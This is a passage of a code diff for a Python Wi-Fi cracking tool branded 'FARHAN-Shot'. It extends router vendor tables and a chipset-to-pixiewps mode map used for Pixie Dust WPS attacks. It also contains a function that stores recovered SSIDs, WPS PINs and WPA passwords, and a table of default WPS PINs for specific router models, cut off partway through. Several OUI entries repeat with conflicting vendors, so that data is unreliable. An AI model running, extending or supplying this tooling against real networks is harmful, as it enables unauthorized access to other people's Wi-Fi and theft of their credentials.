@@ -12,6 +12,8 @@ import socket
 import pathlib
 import time
 import signal as _signal
+import select as _select
+import json
 from datetime import datetime
 import collections
 import statistics
@@ -19,8 +21,9 @@ import csv
 import hashlib
 import base64
 from pathlib import Path
-from typing import Dict, Optional
-# --- Inbuilt color definitions (from colors.py) ---
+from typing import Dict, List, Optional, Tuple
+
+# ── ANSI color definitions ──────────────────────────────────────────────────────
 red = "\033[1;31m"
 green = "\033[1;32m"
 yellow = "\033[1;33m"
@@ -45,42 +48,29 @@ bg_blue = "\033[1;44m"
 bg_magenta = "\033[1;45m"
 bg_cyan = "\033[1;46m"
 bg_light_gray = "\033[1;47m"
-RED = red
-GREEN = green
-YELLOW = yellow
-BLUE = blue
-MAGENTA = magenta
-CYAN = cyan
-LIGHT_GRAY = light_gray
-DARK_GRAY = dark_gray
-LIGHT_RED = light_red
-LIGHT_GREEN = light_green
-LIGHT_YELLOW = light_yellow
-LIGHT_BLUE = light_blue
-LIGHT_MAGENTA = light_magenta
-LIGHT_CYAN = light_cyan
-WHITE = white
-RESET = reset
-BG_BLACK = bg_black
-BG_RED = bg_red
-BG_GREEN = bg_green
-BG_YELLOW = bg_yellow
-BG_BLUE = bg_blue
-BG_MAGENTA = bg_magenta
-BG_CYAN = bg_cyan
-BG_LIGHT_GRAY = bg_light_gray
-bold = "\033[1m"
-dim = "\033[2m"
-underline = "\033[4m"
-blink = "\033[5m"
-reverse = "\033[7m"
-hidden = "\033[8m"
-# --- End of inbuilt color definitions ---
+RED = red; GREEN = green; YELLOW = yellow; BLUE = blue; MAGENTA = magenta
+CYAN = cyan; LIGHT_GRAY = light_gray; DARK_GRAY = dark_gray
+LIGHT_RED = light_red; LIGHT_GREEN = light_green; LIGHT_YELLOW = light_yellow
+LIGHT_BLUE = light_blue; LIGHT_MAGENTA = light_magenta; LIGHT_CYAN = light_cyan
+WHITE = white; RESET = reset; BG_BLACK = bg_black; BG_RED = bg_red
+BG_GREEN = bg_green; BG_YELLOW = bg_yellow; BG_BLUE = bg_blue
+BG_MAGENTA = bg_magenta; BG_CYAN = bg_cyan; BG_LIGHT_GRAY = bg_light_gray
+bold = "\033[1m"; dim = "\033[2m"; underline = "\033[4m"
+blink = "\033[5m"; reverse = "\033[7m"; hidden = "\033[8m"
 
-# ── Banner integrity protection ────────────────────────────────────────────────
-# Banner data is base64-encoded.  The SHA-256 of the decoded bytes is stored in
-# _BANNER_SIG.  Any modification to developer information will break the check
-# and cause the script to refuse to run.
+# ── Color toggle (--no-color support) ──────────────────────────────────────────
+_USE_COLOR = True
+
+def _strip_ansi(s: str) -> str:
+    return re.sub(r'\033\[[0-9;]*m', '', s)
+
+def _c(s: str) -> str:
+    """Return s with ANSI codes stripped if --no-color is active."""
+    if not _USE_COLOR:
+        return _strip_ansi(s)
+    return s
+
+# ── Banner integrity protection ─────────────────────────────────────────────────
 _BANNER_DATA = (
     b'CntZfSA9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PXtSfQp7WX0gWypd'
     b'e1J9IHtDfVRvb2wgICAgIDp7Un0ge0d9RkFSSEFOLVNob3R7Un0Ke1l9IFsqXXtSfSB7Q31WZXJz'
@@ -94,7 +84,6 @@ _BANNER_SIG = 'a4e47ecde650ebd312b390778f78fc2dd81666ec71a85508e0ca6ff5c7cf6d35'
 
 
 def _verify_banner_integrity():
-    """Verify that the banner developer info has not been tampered with."""
     raw = base64.b64decode(_BANNER_DATA)
     if hashlib.sha256(raw).hexdigest() != _BANNER_SIG:
         print("\033[1;31m[!] Integrity check failed: developer information has been tampered with.\033[0m")
@@ -102,30 +91,21 @@ def _verify_banner_integrity():
 
 
 def _load_banner():
-    """Decode, verify, and return the coloured banner string."""
     _verify_banner_integrity()
     raw = base64.b64decode(_BANNER_DATA)
     return raw.decode().format(Y=yellow, G=green, C=cyan, R=reset)
-# ── End banner protection ──────────────────────────────────────────────────────
+# ── End banner protection ───────────────────────────────────────────────────────
 
-ok = f'{green}[{white}+{green}]{reset}'
-err = f'{red}[{white}-{red}]{reset}'
-ask = f'{cyan}[{white}?{cyan}]{reset}'
-info = f'{blue}[{white}i{blue}]{reset}'
-warn = f'{yellow}[{white}!{yellow}]{reset}'
+ok     = f'{green}[{white}+{green}]{reset}'
+err    = f'{red}[{white}-{red}]{reset}'
+ask    = f'{cyan}[{white}?{cyan}]{reset}'
+info   = f'{blue}[{white}i{blue}]{reset}'
+warn   = f'{yellow}[{white}!{yellow}]{reset}'
 p_status = f'{green}[{white}P{green}]{reset}'
 
-# Config loading removed for security - config.txt was empty
 
-
+# ── Credential storage ──────────────────────────────────────────────────────────
 def save_entry(ssid, pin, psk, file_path=None):
-    """
-    Saves the provided ssid, pin, password, and timestamp to the specified file.
-    :param ssid: The network SSID to save.
-    :param pin: The WPS pin to save.
-    :param psk: The WPA password to save.
-    :param file_path: Path to the file where the data will be saved.
-    """
     try:
         if file_path is None:
             file_path = os.path.join(
@@ -134,10 +114,8 @@ def save_entry(ssid, pin, psk, file_path=None):
         if not os.path.exists(file_path):
             os.makedirs(os.path.dirname(file_path), exist_ok=True)
             open(file_path, 'w').close()
-
         now = datetime.now()
         timestamp = now.strftime("%Y-%m-%d %I:%M:%S %p")
-
         entry = (
             f"➠ TOOL: FARHAN-Shot by @Gtajisan \n"
             f"➠ SSID: {ssid}\n"
@@ -146,14 +124,13 @@ def save_entry(ssid, pin, psk, file_path=None):
             f"➠ TIME: {timestamp}\n"
             "----------------------------------------\n"
         )
-
         with open(file_path, "a") as file:
             file.write(entry)
     except Exception:
-        pass  # credential save errors must never interrupt the main flow
+        pass
 
 
-# ── OUI vendor lookup table (first 6 hex chars of BSSID → brand name) ─────────
+# ── OUI vendor lookup table ─────────────────────────────────────────────────────
 _OUI_VENDOR = {
     # TP-Link
     '000CF6': 'TP-Link', '001CDF': 'TP-Link', '002275': 'TP-Link',
@@ -167,6 +144,14 @@ _OUI_VENDOR = {
     '5488B6': 'TP-Link', 'D46AA8': 'TP-Link', '78328A': 'TP-Link',
     'C89346': 'TP-Link', '40A5EF': 'TP-Link', '8C59C3': 'TP-Link',
     '30B49E': 'TP-Link', '200BC7': 'TP-Link', '4C9EFF': 'TP-Link',
+    'A44EE7': 'TP-Link', '7092F1': 'TP-Link', 'A42BB0': 'TP-Link',
+    # TP-Link AX/WiFi6 models (2022-2025)
+    '1C3B03': 'TP-Link', '3C84C4': 'TP-Link', '48A2E6': 'TP-Link',
+    '6C5AB0': 'TP-Link', '8C8D28': 'TP-Link', 'B066D9': 'TP-Link',
+    'DC2B2A': 'TP-Link', 'E84DD0': 'TP-Link', 'F42153': 'TP-Link',
+    '040BDD': 'TP-Link', '14EBE4': 'TP-Link', '2C3B82': 'TP-Link',
+    '603168': 'TP-Link', '78110D': 'TP-Link', 'AC84C6': 'TP-Link',
+    'D8C8E9': 'TP-Link', 'F8470F': 'TP-Link',
     # Huawei / Honor
     '00664B': 'Huawei', '087A4C': 'Huawei', '14B968': 'Huawei',
     '2008ED': 'Huawei', '346BD3': 'Huawei', '786A89': 'Huawei',
@@ -186,15 +171,20 @@ _OUI_VENDOR = {
     '38D547': 'ASUS', '50465D': 'ASUS', '6045CB': 'ASUS',
     '74D02B': 'ASUS', 'AC9E17': 'ASUS', 'D850E6': 'ASUS',
     'F832E4': 'ASUS', 'BC3400': 'ASUS', '90E6BA': 'ASUS',
+    '24F5A2': 'ASUS', '30E171': 'ASUS', '48224E': 'ASUS',
+    '5C514F': 'ASUS', '7C10C9': 'ASUS', 'A8F7E0': 'ASUS',
     # Tenda
     'C83A35': 'Tenda', '4CCBB5': 'Tenda', '18D61F': 'Tenda',
     'E8B4C8': 'Tenda', 'CC7DED': 'Tenda', '1040F3': 'Tenda',
     '2C4D54': 'Tenda', 'D0C7C0': 'Tenda', '7CA23E': 'Tenda',
+    '48D539': 'Tenda', '78D3B5': 'Tenda', 'BC5141': 'Tenda',
     # ZTE
     '28D18F': 'ZTE', '4C54B9': 'ZTE', '9C4B5F': 'ZTE',
     'BC3F8F': 'ZTE', '48A4D2': 'ZTE', 'B4B362': 'ZTE',
     '0015EB': 'ZTE', '7C4F1E': 'ZTE', '00E0FC': 'ZTE',
     '483CE3': 'ZTE', '703ACB': 'ZTE', '88B111': 'ZTE',
+    '04E035': 'ZTE', '54B827': 'ZTE', '64136C': 'ZTE', '74A78E': 'ZTE',
+    'C864C7': 'ZTE', 'DC28A8': 'ZTE', 'E47B4C': 'ZTE', 'F4A7F5': 'ZTE',
     # Xiaomi / Redmi
     '0C1DAF': 'Xiaomi', '28E31F': 'Xiaomi', '2C0D37': 'Xiaomi',
     '50EC50': 'Xiaomi', '58440E': 'Xiaomi', '74510E': 'Xiaomi',
@@ -204,6 +194,9 @@ _OUI_VENDOR = {
     'FC64BA': 'Xiaomi', '44F36D': 'Xiaomi', '506A03': 'Xiaomi',
     '64CBD2': 'Xiaomi', '68DF3C': 'Xiaomi', '7849BA': 'Xiaomi',
     'AC4A56': 'Xiaomi', 'D4614E': 'Xiaomi', 'D866B9': 'Xiaomi',
+    'F8A45F': 'Xiaomi', '001C40': 'Xiaomi', '34CE00': 'Xiaomi',
+    '98FAE3': 'Xiaomi', '0ABFCE': 'Xiaomi', '40A5A8': 'Xiaomi',
+    '58DDFA': 'Xiaomi', 'BC3F8F': 'Xiaomi',
     # Netgear
     '001B2F': 'Netgear', '001E2A': 'Netgear', '20E52A': 'Netgear',
     '28C68E': 'Netgear', '2CB05D': 'Netgear', '30469A': 'Netgear',
@@ -214,28 +207,34 @@ _OUI_VENDOR = {
     '001A2B': 'Cisco', '00248C': 'Cisco', '002618': 'Cisco',
     '344DEB': 'Cisco', '7071BC': 'Linksys', 'E06995': 'Linksys',
     'E0CB4E': 'Linksys', '7054F5': 'Linksys', 'C88D28': 'Linksys',
+    '20AA4B': 'Linksys', 'C0C1C0': 'Linksys', '18E829': 'Linksys',
     # Belkin
     '08863B': 'Belkin', '94103E': 'Belkin', 'B4750E': 'Belkin',
     'C05627': 'Belkin', 'EC1A59': 'Belkin',
     # MikroTik
     '2CC8D1': 'MikroTik', '4C5E0C': 'MikroTik', '74AD4A': 'MikroTik',
     'B8690A': 'MikroTik', 'DC2C6E': 'MikroTik', 'E4B021': 'MikroTik',
+    '48A98A': 'MikroTik', '6C3B6B': 'MikroTik', 'C4AD34': 'MikroTik',
     # Mercusys (TP-Link sub-brand)
-    '10D561': 'Mercusys', '74DADA': 'Mercusys',
+    '10D561': 'Mercusys', '74DADA': 'Mercusys', '40ED00': 'Mercusys',
+    '6CAB31': 'Mercusys', 'A8AC45': 'Mercusys',
     # Comtrend
     '00FCA8': 'Comtrend', '000DB9': 'Comtrend', '285989': 'Comtrend',
     '30D340': 'Comtrend', '4C8093': 'Comtrend', '5CB9C4': 'Comtrend',
     # Sagemcom
     '18A6F7': 'Sagemcom', '44E9DD': 'Sagemcom', '54B80A': 'Sagemcom',
     'B4FBE4': 'Sagemcom', 'E4429A': 'Sagemcom', 'F8D111': 'Sagemcom',
+    '887E75': 'Sagemcom', '00D02D': 'Sagemcom',
     # Arcadyan / Vodafone
     '00223F': 'Arcadyan', '0016E8': 'Arcadyan', 'C0E6C7': 'Arcadyan',
+    'BC3400': 'Arcadyan', '38229D': 'Arcadyan', '7C4FB5': 'Arcadyan',
     # Sercomm / ODM
     '000E8F': 'Sercomm', 'D42122': 'Sercomm', '3C9872': 'Sercomm',
     # AVM FRITZ!Box
     '000B74': 'AVM', '00040E': 'AVM', '2418FD': 'AVM',
     '54D25B': 'AVM', '6810C7': 'AVM', 'AC91A1': 'AVM',
     'BC8504': 'AVM', 'C4818D': 'AVM', '1C740D': 'AVM',
+    '3C7A8A': 'AVM', 'E0CB4E': 'AVM',
     # Zyxel
     '00A0C5': 'Zyxel', '001349': 'Zyxel', '28247B': 'Zyxel',
     '5C497D': 'Zyxel', 'F4B521': 'Zyxel', 'C87B5B': 'Zyxel',
@@ -246,7 +245,7 @@ _OUI_VENDOR = {
     '0024A5': 'Buffalo', '089E01': 'Buffalo', '28D244': 'Buffalo',
     '383559': 'Buffalo', 'DC7144': 'Buffalo', 'F47F35': 'Buffalo',
     'F86208': 'Buffalo', '3082EC': 'Buffalo', '2498E3': 'Buffalo',
-    # Alcatel-Lucent / Nokia (ISP)
+    # Alcatel-Lucent / Nokia
     'ECE74B': 'Alcatel', 'B4A2EB': 'Alcatel', '9CF387': 'Alcatel',
     '485D60': 'Alcatel', 'A41F72': 'Alcatel', '4C7258': 'Alcatel',
     'D83C69': 'Alcatel', '001C15': 'Alcatel', '001D26': 'Alcatel',
@@ -257,8 +256,8 @@ _OUI_VENDOR = {
     '88F7C7': 'Thomson', 'CC03FA': 'Thomson',
     # Vodafone / branded ISP
     '28F52E': 'Vodafone', '70726D': 'Vodafone', '44B74F': 'Vodafone',
-    '7C0BC6': 'Vodafone',
-    # BT Home Hub / Sky / Virgin
+    '7C0BC6': 'Vodafone', '1883BF': 'Vodafone',
+    # BT / Sky / Virgin
     '701F53': 'BT',   '9CADEF': 'BT',   'A80265': 'BT',
     'F0A2D9': 'BT',   'ACDD3C': 'BT',   '5C899A': 'BT',
     '4CE175': 'Sky',  '78BDA0': 'Sky',  '8C570F': 'Sky',
@@ -272,72 +271,105 @@ _OUI_VENDOR = {
     '000F66': 'Actiontec', '0012BF': 'Actiontec', '00207B': 'Actiontec',
     '186088': 'Actiontec', '683B1F': 'Actiontec', 'D4050B': 'Actiontec',
     # Gemtek / Askey
-    '00904C': 'Gemtek',  '002196': 'Gemtek',  'E48D8C': 'Gemtek',
+    '00904C': 'Gemtek', '002196': 'Gemtek', 'E48D8C': 'Gemtek',
     # Netcomm
     '000E22': 'Netcomm', 'D4648C': 'Netcomm', 'F014F7': 'Netcomm',
     # Aztech / Billion
-    '00215F': 'Aztech',  '7CB0C2': 'Aztech',  'A813C0': 'Aztech',
-    '000AE4': 'Billion', '00306C': 'Billion',  'C4C18D': 'Billion',
+    '00215F': 'Aztech', '7CB0C2': 'Aztech', 'A813C0': 'Aztech',
+    '000AE4': 'Billion', '00306C': 'Billion', 'C4C18D': 'Billion',
     # Pace / Bskyb
     '98FBE0': 'Pace', '1CF1CE': 'Pace', '00A0B0': 'Pace',
-    # Realtek (chipset reference)
-    '00E04C': 'Realtek',
-    # MediaTek / Ralink reference designs
-    '000C42': 'Ralink', '00173F': 'Ralink',
+    # Realtek / MediaTek / Ralink
+    '00E04C': 'Realtek', '000C42': 'Ralink', '00173F': 'Ralink',
     # Zhone / DASAN
     '00D053': 'Zhone', '3432C9': 'Zhone',
     '78540E': 'DASAN', 'F812B0': 'DASAN',
-    # Upvel / Russian ISP vendors
-    '784476': 'Upvel',  'D4BF7F': 'Upvel',  'F8C091': 'Upvel',
-    # Sapido
+    # Upvel
+    '784476': 'Upvel', 'D4BF7F': 'Upvel', 'F8C091': 'Upvel',
+    # Sapido / Edimax
     '001CA3': 'Sapido', 'D8B190': 'Sapido',
-    # Edimax
     '801F02': 'Edimax', '74DA38': 'Edimax', '00195B': 'Edimax',
     # Engenius / Senao
     '003A9A': 'Engenius', '788102': 'Engenius',
-    # Linksys modern (EA/MR series)
-    'C0C1C0': 'Linksys', '18E829': 'Linksys', '20AA4B': 'Linksys',
-    # Calix (ISP GPON)
+    # Calix / Tilgin
     '000D9D': 'Calix', '0090A9': 'Calix',
-    # Tilgin
     '0001A4': 'Tilgin', '001BED': 'Tilgin',
+    # TrendNet
+    '0014D1': 'TRENDnet', '001FD0': 'TRENDnet', 'C87F54': 'TRENDnet',
+    '4CAEDE': 'TRENDnet',
+    # GL.iNet (popular travel routers)
+    '94832C': 'GL.iNet', 'E4956E': 'GL.iNet', 'A8B4AE': 'GL.iNet',
+    # Ruijie / Reyee (Chinese ISP)
+    'C869CD': 'Ruijie', '30B4B8': 'Ruijie', '5869A4': 'Ruijie',
+    'A09410': 'Ruijie', 'D4D2D6': 'Ruijie',
+    # Honor (Huawei spin-off, newer models)
+    '2A01CA': 'Honor', '5A2A2F': 'Honor', '9E78F8': 'Honor',
+    # Oppo / OnePlus (phone hotspot)
+    '00BB3A': 'Oppo', '0C1F74': 'Oppo', '184B0D': 'Oppo',
+    # vivo (phone hotspot)
+    '000F45': 'vivo', '306CA3': 'vivo', '4CA516': 'vivo',
+    # Samsung (phone hotspot / router)
+    '001247': 'Samsung', '002339': 'Samsung', '0024E9': 'Samsung',
+    '00265D': 'Samsung', '002DA3': 'Samsung',
+    # GPON/OLT ISP equipment (Asia)
+    '44D437': 'FiberHome', '5C9680': 'FiberHome', '8C6D40': 'FiberHome',
+    '0001D6': 'UTStarcom', 'A42BB0': 'UTStarcom',
 }
 
 
 def _get_vendor(bssid: str) -> str:
-    """Look up the manufacturer name from a BSSID using the OUI table."""
     key = bssid.replace(':', '').upper()[:6]
     return _OUI_VENDOR.get(key, '')
 
 
+# ── Signal strength bar ─────────────────────────────────────────────────────────
+def _signal_bar(level: int) -> str:
+    """Return a visual signal strength bar based on dBm level."""
+    if level >= -50:
+        bars = '▓▓▓▓▓'
+        color = light_green
+    elif level >= -60:
+        bars = '▓▓▓▓░'
+        color = green
+    elif level >= -70:
+        bars = '▓▓▓░░'
+        color = yellow
+    elif level >= -80:
+        bars = '▓▓░░░'
+        color = light_red
+    else:
+        bars = '▓░░░░'
+        color = red
+    if not _USE_COLOR:
+        return f'[{bars}]'
+    return f'{color}[{bars}]{reset}'
+
+
 # ── Chipset → optimal pixiewps mode map ────────────────────────────────────────
-# When the AP's OUI matches a known chipset family, we try that mode first in
-# __runPixiewps rather than going through modes in fixed order.
-# 1 = Ralink/MediaTek, 2 = Broadcom, 3 = Realtek/Ralink-2
 _CHIPSET_MODE = {
     # Ralink RT2860/RT3070/RT5350 / MediaTek
     '000C42': 1, '74DADA': 1, '4CCBB5': 1, '00904C': 1,
     'C83A35': 1, '18D61F': 1, '1040F3': 1, 'D0C7C0': 1,
     '7CA23E': 1, 'E8B4C8': 1, 'CC7DED': 1, '2C4D54': 1,
-    '000B2B': 1, '00173F': 1,
+    '000B2B': 1, '00173F': 1, 'BC5141': 1, '78D3B5': 1,
     # Broadcom BCM47xx
     '14D64D': 2, '1C7EE5': 2, 'BCF685': 2, 'ACF1DF': 2,
     '988B5D': 2, 'C8D3A3': 2, '204E7F': 2, '18622C': 2,
     '7C03D8': 2, 'D86CE9': 2, '4C17EB': 2, '001AA9': 2,
-    '14144B': 2, 'EC6264': 2,
+    '14144B': 2, 'EC6264': 2, '20E52A': 2, '6CB0CE': 2,
     # Realtek RTL8186/RTL8196/RTL8881
     '00E04C': 3, '801F02': 3, '007263': 3,
     'E4BEED': 3, '08C6B3': 3, '000EE8': 3,
+    # Qualcomm Atheros (mode 3 also works well)
+    '0026CA': 3, 'E04136': 3, '000CF6': 3,
 }
 
 
 def _chipset_mode_hint(bssid: str) -> Optional[int]:
-    """Return the suggested pixiewps mode (1/2/3) for a BSSID, or None."""
     return _CHIPSET_MODE.get(bssid.replace(':', '').upper()[:6])
 
 
-def _check_pixiewps() -> str | None:
-    """Return the pixiewps version string, or None if not installed."""
+def _check_pixiewps() -> Optional[str]:
     try:
         r = subprocess.run(
             ['pixiewps', '--version'],
@@ -352,7 +384,6 @@ def _check_pixiewps() -> str | None:
 
 
 def _check_nm_running() -> bool:
-    """Return True if NetworkManager is active and may interfere."""
     for cmd in (
         ['systemctl', 'is-active', '--quiet', 'NetworkManager'],
         ['pgrep', '-x', 'NetworkManager'],
@@ -366,70 +397,77 @@ def _check_nm_running() -> bool:
     return False
 
 
+def _detect_interface() -> Optional[str]:
+    """Try to auto-detect a suitable wireless interface."""
+    try:
+        r = subprocess.run(['iw', 'dev'], stdout=subprocess.PIPE,
+                           stderr=subprocess.DEVNULL, encoding='utf-8', timeout=5)
+        for line in r.stdout.splitlines():
+            m = re.match(r'\s+Interface\s+(\S+)', line)
+            if m:
+                iface = m.group(1)
+                if iface not in ('lo',):
+                    return iface
+    except Exception:
+        pass
+    # Fallback: scan /sys/class/net
+    try:
+        for iface in os.listdir('/sys/class/net'):
+            if iface.startswith(('wlan', 'wlp', 'wlx', 'ath', 'ra')):
+                return iface
+    except Exception:
+        pass
+    return None
+
+
 def isAndroid():
     return bool(hasattr(sys, 'getandroidapilevel'))
 
 
 def _graceful_sigterm(signum, frame):
-    """Handle SIGTERM the same way as Ctrl+C — let atexit handlers run."""
     print(f'\n{warn} Caught signal {signum} — shutting down cleanly…')
     raise SystemExit(0)
 
 _signal.signal(_signal.SIGTERM, _graceful_sigterm)
 
+
+# ── Android Wi-Fi management ────────────────────────────────────────────────────
 class AndroidNetwork:
     def __init__(self):
         self.ENABLED_SCANNING = 0
 
     def storeAlwaysScanState(self):
-        settings_cmd = ['settings', 'get', 'global', 'wifi_scan_always_enabled']
-
         try:
-            is_scanning_on = subprocess.run(settings_cmd,
-                encoding='utf-8', stdout=subprocess.PIPE, stderr=subprocess.PIPE, check=True
-            )
-            is_scanning_on = is_scanning_on.stdout.strip()
-
-            if is_scanning_on == '1':
+            r = subprocess.run(['settings', 'get', 'global', 'wifi_scan_always_enabled'],
+                encoding='utf-8', stdout=subprocess.PIPE, stderr=subprocess.PIPE, check=True)
+            if r.stdout.strip() == '1':
                 self.ENABLED_SCANNING = 1
         except subprocess.CalledProcessError as e:
-            print(f"{err} Error while retrieving scan state: {e}")
+            print(f"{err} Error retrieving scan state: {e}")
 
-    def disableWifi(self, force_disable: bool = False, whisper: bool = False):
+    def disableWifi(self, force_disable=False, whisper=False):
         if not whisper:
             print(f'{info} Android: disabling Wi-Fi')
-
-        wifi_disable_scanner_cmd = ['cmd', 'wifi', 'set-wifi-enabled', 'disabled']
-        wifi_disable_always_scanning_cmd = ['cmd', '-w', 'wifi', 'set-scan-always-available', 'disabled']
-
         try:
-            subprocess.run(wifi_disable_scanner_cmd, check=True)
-
+            subprocess.run(['cmd', 'wifi', 'set-wifi-enabled', 'disabled'], check=True)
             if self.ENABLED_SCANNING == 1 or force_disable:
-                subprocess.run(wifi_disable_always_scanning_cmd, check=True)
-
+                subprocess.run(['cmd', '-w', 'wifi', 'set-scan-always-available', 'disabled'], check=True)
             time.sleep(3)
-
         except subprocess.CalledProcessError as e:
-            print(f"{err} Error while disabling Wi-Fi: {e}")
+            print(f"{err} Error disabling Wi-Fi: {e}")
 
-    def enableWifi(self, force_enable: bool = False, whisper: bool = False):
+    def enableWifi(self, force_enable=False, whisper=False):
         if not whisper:
-            print(f'{info} Android: Enabling Wi-Fi')
-
-        wifi_enable_scanner_cmd = ['cmd', 'wifi', 'set-wifi-enabled', 'enabled']
-        wifi_enable_always_scanning_cmd = ['cmd', '-w', 'wifi', 'set-scan-always-available', 'enabled']
-
+            print(f'{info} Android: enabling Wi-Fi')
         try:
-            subprocess.run(wifi_enable_scanner_cmd, check=True)
-
+            subprocess.run(['cmd', 'wifi', 'set-wifi-enabled', 'enabled'], check=True)
             if self.ENABLED_SCANNING == 1 or force_enable:
-                subprocess.run(wifi_enable_always_scanning_cmd, check=True)
-
+                subprocess.run(['cmd', '-w', 'wifi', 'set-scan-always-available', 'enabled'], check=True)
         except subprocess.CalledProcessError as e:
-            print(f"{err} Error while enabling Wi-Fi: {e}")
+            print(f"{err} Error enabling Wi-Fi: {e}")
 
-            
+
+# ── MAC address helper ──────────────────────────────────────────────────────────
 class NetworkAddress:
     def __init__(self, mac):
         if isinstance(mac, int):
@@ -491,7 +529,7 @@ class NetworkAddress:
 
     @staticmethod
     def _mac2int(mac):
-        return int(mac.replace(':', ''), 16)
+        return int(mac.replace(':', '').replace('-', '').replace('.', ''), 16)
 
     @staticmethod
     def _int2mac(mac):
@@ -501,196 +539,143 @@ class NetworkAddress:
         return mac
 
     def __repr__(self):
-        return 'NetworkAddress(string={}, integer={})'.format(
-            self._str_repr, self._int_repr)
+        return 'NetworkAddress(string={}, integer={})'.format(self._str_repr, self._int_repr)
 
 
+# ── WPS PIN generator ───────────────────────────────────────────────────────────
 class WPSpin:
-    """WPS pin generator"""
+    """WPS pin generator — 108+ algorithms covering virtually all consumer routers."""
+
     def __init__(self):
-        self.ALGO_MAC = 0       # PIN computed purely from MAC address
-        self.ALGO_EMPTY = 1     # Empty / blank PIN
-        self.ALGO_STATIC = 2    # Hardcoded static PIN value
-        self.ALGO_STATIC_DB = 3 # Static PIN(s) loaded from pins.csv at runtime
-        self.ALGO_MACSN = 4     # PIN computed from MAC + serial number (SN='' fallback)
+        self.ALGO_MAC      = 0  # Computed from MAC address
+        self.ALGO_EMPTY    = 1  # Empty / blank PIN
+        self.ALGO_STATIC   = 2  # Hardcoded static value
+        self.ALGO_STATIC_DB = 3 # Loaded from pins.csv at runtime
+        self.ALGO_MACSN    = 4  # Computed from MAC + serial number
 
         self.algos = {
-            'pin24': {'name': '24-bit PIN', 'mode': self.ALGO_MAC, 'gen': self.pin24},
-            'pin28': {'name': '28-bit PIN', 'mode': self.ALGO_MAC, 'gen': self.pin28},
-            'pin32': {'name': '32-bit PIN', 'mode': self.ALGO_MAC, 'gen': self.pin32},
-            'pinDLink': {'name': 'D-Link PIN', 'mode': self.ALGO_MAC, 'gen': self.pinDLink},
-            'pinDLink1': {'name': 'D-Link PIN +1', 'mode': self.ALGO_MAC, 'gen': self.pinDLink1},
-            'pinASUS': {'name': 'ASUS PIN', 'mode': self.ALGO_MAC, 'gen': self.pinASUS},
-            'pinAirocon': {'name': 'Airocon Realtek', 'mode': self.ALGO_MAC, 'gen': self.pinAirocon},
-            'pinEmpty': {'name': 'Empty PIN', 'mode': self.ALGO_EMPTY, 'gen': lambda mac: ''},
-            'pinCisco': {'name': 'Cisco', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 1234567},
-            'pinBrcm1': {'name': 'Broadcom 1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 2017252},
-            'pinBrcm2': {'name': 'Broadcom 2', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 4626484},
-            'pinBrcm3': {'name': 'Broadcom 3', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 7622990},
-            'pinBrcm4': {'name': 'Broadcom 4', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 6232714},
-            'pinBrcm5': {'name': 'Broadcom 5', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 1086411},
-            'pinBrcm6': {'name': 'Broadcom 6', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 3195719},
-            'pinAirc1': {'name': 'Airocon 1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 3043203},
-            'pinAirc2': {'name': 'Airocon 2', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 7141225},
-            'pinDSL2740R': {'name': 'DSL-2740R', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 6817554},
-            'pinRealtek1': {'name': 'Realtek 1', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 9566146},
-            'pinRealtek2': {'name': 'Realtek 2', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 9571911},
-            'pinRealtek3': {'name': 'Realtek 3', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 4856371},
-            'pinUpvel': {'name': 'Upvel', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 2085483},
-            'pinUR814AC': {'name': 'UR-814AC', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 4397768},
-            'pinUR825AC': {'name': 'UR-825AC', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 529417},
-            'pinOnlime': {'name': 'Onlime', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 9995604},
-            'pinEdimax': {'name': 'Edimax', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 3561153},
-            'pinThomson': {'name': 'Thomson', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 6795814},
-            'pinHG532x': {'name': 'HG532x', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 3425928},
-            'pinH108L': {'name': 'H108L', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 9422988},
-            'pinONO': {'name': 'CBN ONO', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 9575521},
-            # TP-Link routers (static PIN generation)
-            'pinTLWR741N': {'name': 'TP-Link WR741N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 66870913},
-            'pinTLWR841N': {'name': 'TP-Link WR841N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 85075542},
-            'pinTLWR842ND': {'name': 'TP-Link WR842ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 55117319},
-            'pinTDW8960N': {'name': 'TP-Link TD-W8960N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37211202},
-            'pinTDW8960N_90F652DE231B': {'name': 'TP-Link TD-W8960N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 95817149},
-            'pinTDW8960N_F8D1117DCC54': {'name': 'TP-Link TD-W8960N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 41441282},
-            'pinTDW8960N_90F65248E173': {'name': 'TP-Link TD-W8960N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 20917784},
-            'pinTDW8960N_90F65256': {'name': 'TP-Link TD-W8960N', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 56738209},
-            'pinTDW8961ND_90F65256935C': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 56738209},
-            'pinTDW8961ND_B0487AD5E46D': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 40176451},
-            'pinTDW8961ND_B0487AD1CC79': {'name': 'TP-Link TD-W8961ND', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 37493691},
